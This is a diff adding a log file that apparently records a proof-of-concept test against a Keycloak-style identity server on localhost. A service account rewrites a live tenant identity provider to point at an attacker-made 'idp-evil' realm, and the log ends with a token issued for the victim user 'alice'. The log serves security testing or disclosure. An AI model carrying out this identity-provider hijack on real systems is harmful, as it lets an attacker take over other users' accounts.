@@ -1,0 +1,28 @@
+nava-onboarding roles now: ['create-client', 'manage-identity-providers', 'manage-organizations', 'manage-users', 'view-clients']
+evil realm: 201 b''
+victim link: 204 b''
+OK 200 GET /identity-provider/instances/idp-tenant-a  [U6 read live IdP]
+OK 204 PUT /identity-provider/instances/idp-tenant-a  [U6 rewrite live IdP (alias kept)]
+hop 0: 303 http://localhost:18191/realms/nava/protocol/openid-connect/auth?client_id=nava-web&redirect_uri=http%3A%2F%2Fl
+hop 1: 303 http://localhost:18191/realms/nava/broker/idp-tenant-a/login?session_code=LrpGz6xm5vY_m6TcH9OanB56f9HyRiYeAJHw
+hop 2: 200 http://localhost:18191/realms/idp-evil/protocol/openid-connect/auth?scope=openid+email+profile&state=P9R-Nwm3r
+hop 3: 302 http://localhost:18191/realms/idp-evil/login-actions/authenticate?session_code=n8MyrPJOgXljlLp2U7lQl_veXGPUizg
+hop 4: 302 http://localhost:18191/realms/nava/broker/idp-tenant-a/endpoint?state=P9R-Nwm3rSqnQYZganvA3JOgXG6VFCOJc0db9oBj
+   back at client; error= None
+U6 RESULT: {
+ "code_obtained": true,
+ "sub_is_alice": true,
+ "sub": "5b8c29e6-1ae8-419c-b964-167a0ed0dc57",
+ "iss": "http://localhost:18191/realms/nava",
+ "azp": "nava-web",
+ "aud": "nava-api",
+ "email": "alice@tenant-a.test",
+ "organization": {
+  "tenant-a": {
+   "id": "00000000-0000-4000-8000-0000000000a1"
+  }
+ },
+ "identity_provider": {
+  "idp": "idp-tenant-a"
+ }
+}
